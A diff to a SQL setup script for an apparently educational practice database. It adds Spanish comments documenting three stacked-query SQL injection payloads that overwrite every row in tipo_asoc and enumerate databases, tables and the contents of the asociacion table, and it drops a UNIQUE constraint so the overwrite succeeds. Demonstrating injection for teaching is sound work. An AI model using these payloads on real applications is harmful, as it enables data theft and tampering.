@@ -1,3 +1,52 @@
+/* 
+-------- CONSULTA FORMADA AL HACER LA INYECCIÓN DE OBTENCION DE BASES DE DATOS ---------- 
+
+· SE INTRODUCE:                 x'; SELECT schema_name FROM information_schema.schemata; -- 
+
+· SE FORMA:                     UPDATE tipo_asoc SET nombre = 'x'; SELECT schema_name FROM information_schema.schemata; -- ' WHERE idTipoAsoc = 6;
+
+· DEVUELVE:                     Cambia el valor de la columna nombre de todas las filas de la tabla tipo_asoc a 'x' y muestra todas las bases de datos a las que el usuario conectado tiene acceso
+
+*/
+
+
+
+
+
+
+/* 
+-------- CONSULTA FORMADA AL HACER LA INYECCIÓN DE OBTENCION DE BASES DE DATOS ---------- 
+
+· SE INTRODUCE:                 x'; SELECT table_name FROM information_schema.tables WHERE table_schema = DATABASE(); --  
+
+· SE FORMA:                     UPDATE tipo_asoc SET nombre = 'x'; SELECT table_name FROM information_schema.tables WHERE table_schema = DATABASE(); -- ' WHERE idTipoAsoc = 6;
+
+· DEVUELVE:                     Cambia el valor de la columna nombre de todas las filas de la tabla tipo_asoc a 'x' y muestra el nombre de la base de datos que está usando la aplicación
+
+*/
+
+
+
+
+
+/* 
+-------- CONSULTA FORMADA AL HACER LA INYECCIÓN DE OBTENCION DE DATOS ---------- 
+
+· SE INTRODUCE:                 hola'; SELECT * FROM asociacion; -- 
+
+· SE FORMA:                     UPDATE tipo_asoc SET nombre = 'hola'; SELECT * FROM asociacion; -- ' WHERE idTipoAsoc = 6;
+
+· DEVUELVE:                     Cambia el valor de la columna nombre de todas las filas de la tabla tipo_asoc a 'hola' y trae todos los datos de la tabla asociacion
+
+*/
+
+
+
+
+
+
+/* ------------ SCRIPT PARA CREAR LA BASE DE DATOS QUE SE VA A USAR ---------------------- */
+
 CREATE DATABASE practicaConABP;
 
 
@@ -8,7 +57,7 @@ USE practicaConABP;
 
 CREATE TABLE tipo_asoc(
 	idTipoAsoc SMALLINT UNSIGNED PRIMARY KEY AUTO_INCREMENT,
-    nombre VARCHAR(40) NOT NULL UNIQUE
+    nombre VARCHAR(40) NOT NULL
 );
 
 CREATE TABLE asociacion(
